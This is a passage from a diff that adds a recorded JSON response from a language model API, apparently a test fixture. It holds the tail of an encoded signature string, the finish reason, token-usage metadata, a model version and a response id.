eA29co4y5rz8Xv/OK3Q3EGTBgTpPuw4krJuxVi38Z6+YiTD7eJRkHp4et0PSfWVL6IqfX5pmR0xk3kmt4LLTJ2Wv1u0EsmEZmXh1+FuG7wOuSuUroemJ8KtRCjfo6mQiMVwo7GJ6Mr2WJHgNtvag6pN+XpprkVfPtvK2zy+8yh2GMiJIzNzOa0bC9tv19wJ1JyVZSwQh7HGDhOBgTaOJl7xdPVHKfwnVvKbM9kwp388EI8q87NndTxcq/2vlPNDqFzqCDKbVkLKhk43p+eHA05FpyWA1U+Di7XunaT3xo4L3Z5zyGfoBzbxX5fwx0mfjUdyveAbj/skCOt1ePq3txCqpeEQCNSWeSlfqzdXQXyUVezNphP7TZPrCDrHNBQ9kFgfE="
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 6032,
+   "candidatesTokenCount": 688,
+   "totalTokenCount": 9622,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 6032
+    }
+   ],
+   "thoughtsTokenCount": 2902,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "20gUa9aVGY6-nsEPzO3dsAg"
+ }
+}
